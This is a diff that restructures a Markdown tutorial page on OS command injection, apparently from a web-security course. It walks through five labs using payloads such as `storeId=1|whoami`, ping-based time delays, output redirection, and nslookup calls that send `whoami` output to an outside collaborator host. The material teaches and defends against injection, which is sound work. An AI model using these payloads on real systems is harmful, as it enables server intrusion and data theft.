@@ -2,30 +2,20 @@
 
 # OS command injection
 
-> **In plain words:** Input from a web page is run as a command on the server.
+| At a glance | |
+|---|---|
+| **What it means** | Input from a web page is run as a command on the server. |
+| **What can go wrong** | The attacker runs commands on the server. |
+| **Best fix** | Don't run system commands with user input. If you must, allow only fixed values. |
+| **Practice** | 5 labs, step by step |
 
-You ask the website to check the stock. Behind the scenes it types a command on its own computer. So what if you add a second command to your question? The computer just does as it's told.
+**Go to:** [What it is](#what-it-is) · [Impact](#impact) · [Labs](#labs) · [Command separators](#command-separators) · [Mitigation](#mitigation)
 
-**On this page:** [So, what is it?](#so-what-is-it) · [Impact: why should you care?](#impact-why-should-you-care) · [Labs](#labs) · [Command separators](#command-separators) · [Mitigation: how do we fix it?](#mitigation-how-do-we-fix-it)
-
-<details>
-<summary><b>Jump to a lab (5)</b></summary>
-
-1. [Simple command injection](#lab-simple-command-injection)
-2. [Blind injection with a time delay](#lab-blind-injection-with-a-time-delay)
-3. [Blind injection with output redirection](#lab-blind-injection-with-output-redirection)
-4. [Blind injection with an external server](#lab-blind-injection-with-an-external-server)
-5. [Blind injection with data theft](#lab-blind-injection-with-data-theft)
-
-</details>
-
-## So, what is it?
+## What it is
 
 The app passes user input to the operating system without proper checks. An attacker can then run commands and may take over the application and its data.
 
-## Impact: why should you care?
-
-This one is as bad as it sounds:
+## Impact
 
 - The attacker runs commands on the server.
 - All application data can be read or changed.
@@ -34,15 +24,16 @@ This one is as bad as it sounds:
 
 ## Labs
 
-We start by asking the server a simple question: who are you?
+Select a lab to open its steps.
 
-### Lab: Simple command injection
+<details>
+<summary><b>Lab 1: Simple command injection</b></summary>
 
-**Your goal:** Find out which user the server runs as.
+**Goal:** Find out which user the server runs as.
 
-**The method:** The `|` symbol passes control to a second command.
+**Method:** The `|` symbol passes control to a second command.
 
-**Let's do it, step by step**
+**Steps**
 
 1. Open a product, click **Check stock** and send the request to Repeater.
 2. Find `storeId` and change it to:
@@ -53,13 +44,16 @@ storeId=1|whoami
 
 3. The reply contains the user name.
 
-### Lab: Blind injection with a time delay
+</details>
 
-**Your goal:** Prove that a command ran when nothing is shown.
+<details>
+<summary><b>Lab 2: Blind injection with a time delay</b></summary>
 
-**The method:** `ping` with a count takes a known time. A slow reply is your proof.
+**Goal:** Prove that a command ran when nothing is shown.
 
-**Let's do it, step by step**
+**Method:** `ping` with a count takes a known time. A slow reply is your proof.
+
+**Steps**
 
 1. Send the **Submit feedback** request to Repeater.
 2. Test each field: name, email, subject and message. Here, `email` is the weak one.
@@ -71,13 +65,16 @@ email=x||ping+-c+10+127.0.0.1||
 
 4. The reply takes about 10 seconds.
 
-### Lab: Blind injection with output redirection
+</details>
 
-**Your goal:** Read the result of `whoami`.
+<details>
+<summary><b>Lab 3: Blind injection with output redirection</b></summary>
 
-**The method:** Save the output in a folder that the website serves, then open the file.
+**Goal:** Read the result of `whoami`.
 
-**Let's do it, step by step**
+**Method:** Save the output in a folder that the website serves, then open the file.
+
+**Steps**
 
 1. Change `email` in the feedback request:
 
@@ -94,13 +91,16 @@ GET /image?filename=output.txt
 
 4. The reply contains the user name.
 
-### Lab: Blind injection with an external server
+</details>
 
-**Your goal:** Make the server contact you.
+<details>
+<summary><b>Lab 4: Blind injection with an external server</b></summary>
 
-**The method:** `nslookup` asks for your domain name, and Collaborator records it.
+**Goal:** Make the server contact you.
 
-**Let's do it, step by step**
+**Method:** `nslookup` asks for your domain name, and Collaborator records it.
+
+**Steps**
 
 1. Change `email`:
 
@@ -110,13 +110,16 @@ email=x||nslookup+x.YOUR-COLLABORATOR||
 
 2. Open **Collaborator** and poll. A DNS lookup proves that the command ran.
 
-### Lab: Blind injection with data theft
+</details>
 
-**Your goal:** Receive the output of a command.
+<details>
+<summary><b>Lab 5: Blind injection with data theft</b></summary>
 
-**The method:** Backticks run a command first and place its result in the domain name.
+**Goal:** Receive the output of a command.
 
-**Let's do it, step by step**
+**Method:** Backticks run a command first and place its result in the domain name.
+
+**Steps**
 
 1. Change `email`:
 
@@ -126,6 +129,8 @@ email=||nslookup+`whoami`.YOUR-COLLABORATOR||
 
 2. Poll **Collaborator**. The user name is the first part of the domain name.
 3. Submit it.
+
+</details>
 
 ## Command separators
 
@@ -141,9 +146,7 @@ On Unix, a command can also run inside another one:
 $(command)
 ```
 
-## Mitigation: how do we fix it?
-
-The best fix is to never give the input a chance:
+## Mitigation
 
 The best fix is not to call operating system commands from application code. If you have to:
 
@@ -152,9 +155,5 @@ The best fix is not to call operating system commands from application code. If 
 - Allow only letters and digits, with no spaces or symbols.
 
 ---
-
-### Before you go
-
-From a stock check to a command line. Quite a trip! Next, a letter with a hidden errand inside.
 
 Previous: [NoSQL injection](10-nosql-injection.md) | Next: [XML injection and XXE](12-xml-injection-xxe.md)
